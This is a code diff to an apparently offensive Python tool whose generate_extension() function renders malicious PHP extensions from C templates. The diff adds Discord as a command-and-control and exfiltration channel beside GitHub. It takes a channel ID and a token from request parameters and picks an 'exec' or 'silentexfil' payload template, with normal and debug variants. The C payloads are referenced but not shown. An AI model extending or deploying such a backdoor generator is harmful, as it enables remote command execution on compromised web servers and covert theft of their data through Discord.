@@ -158,6 +158,15 @@ def generate_extension():
                     extra_functionality_template = 'php_extensions/https/https_exec_call_github.c'
                 else:
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_github.c'
+            case 'discord' | 'discorddebug':
+                discord_channel_id = request.args.get("discord_channel_id")
+                discord_reset_token = request.args.get("discord_reset_token")
+
+                if request.args.get("silent", "false").lower() == "false":
+                    extra_functionality_template = 'php_extensions/https/https_exec_call_discord.c'
+                else:
+                    extra_functionality_template = 'php_extensions/https/https_silentexfil_call_discord.c'
+
             case _:
                 pass
 
@@ -225,6 +234,22 @@ def generate_extension():
                     "php_extensions/https/https_base_debug_github.c",
                     exfil_method = function_required
                 )
+            case 'discord':
+                function_required = render_template("php_extensions/https/https_function_discord.c")
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    discord_reset_token=discord_reset_token,
+                    channel_id=discord_channel_id
+                )
+                extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
+            case 'discorddebug':
+                function_required = render_template("php_extensions/https/https_function_discord_debug.c")
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    discord_reset_token=discord_reset_token,
+                    channel_id=discord_channel_id
+                )
+                extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
             case _:
                 # TODO: Just create a simple extension
                 pass
